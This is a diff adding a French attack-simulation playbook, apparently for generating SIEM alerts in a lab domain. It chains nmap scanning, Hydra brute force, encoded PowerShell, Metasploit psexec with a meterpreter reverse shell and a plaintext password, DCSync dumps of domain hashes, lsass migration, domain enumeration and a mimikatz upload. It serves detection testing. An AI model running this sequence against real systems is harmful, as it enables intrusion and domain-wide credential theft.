@@ -1,0 +1,48 @@
+# Reconnaissance reseau et enumeration des services
+    sudo nmap -A 192.168.10.1
+    sudo nmap -A 192.168.10.54
+
+# Tentatives de brute force / password spraying sur SSH et SMB
+    hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.10.1 -t 4 -V
+    hydra -l Administrator -P /usr/share/wordlists/rockyou.txt smb://192.168.10.54  -V
+
+# Execution PowerShell encodee pour simuler une commande suspecte
+    powershell.exe -EncodedCommand dABlAHMAdAA=
+    $cmd = "Write-Host 'test'"
+    $bytes = [System.Text.Encoding]::Unicode.GetBytes($cmd)
+    $encoded = [Convert]::ToBase64String($bytes)
+    powershell.exe -EncodedCommand $encoded
+
+# Exploitation SMB via Metasploit sur une cible de test
+    msfconsole
+    use exploit/windows/smb/psexec 
+    set payload windows/x64/meterpreter/reverse_tcp
+    set smbuser Administrator
+    set smbpass Firas123
+    set rhosts 192.168.10.54
+
+# Post-exploitation: chargement d'outils et collecte d'identifiants
+    meterpreter > load kiwi
+# DCSync - recuperation de hashes AD pour generer une alerte
+    meterpreter > dcsync_ntlm krbtgt
+    meterpreter > lsa_dump_dcsync /domain:siem.local /all /csv
+
+# Migration vers un processus systeme pour simuler une technique d'evasion
+    meterpreter > migrate -N lsass.exe
+
+# Enumeration apres acces pour produire des journaux de domaine et de machine
+    meterpreter > shell
+    C:\> whoami /all
+    C:\> ipconfig /all
+    C:\> net user /domain
+    C:\> net group "Domain Admins" /domain
+    C:\> net localgroup administrators
+    C:\> nltest /domain_trusts
+    C:\> dsquery user -limit 100
+    C:\> wmic useraccount list full
+
+# Depot puis suppression d'un outil pour simuler une activite de nettoyage
+    meterpreter > shell
+    upload /usr/share/windows-resources/mimikatz/x64/mimikatz.exe C:\\temp\\mimikatz.exe
+    rm C:\\temp\\mimikatz.exe
+
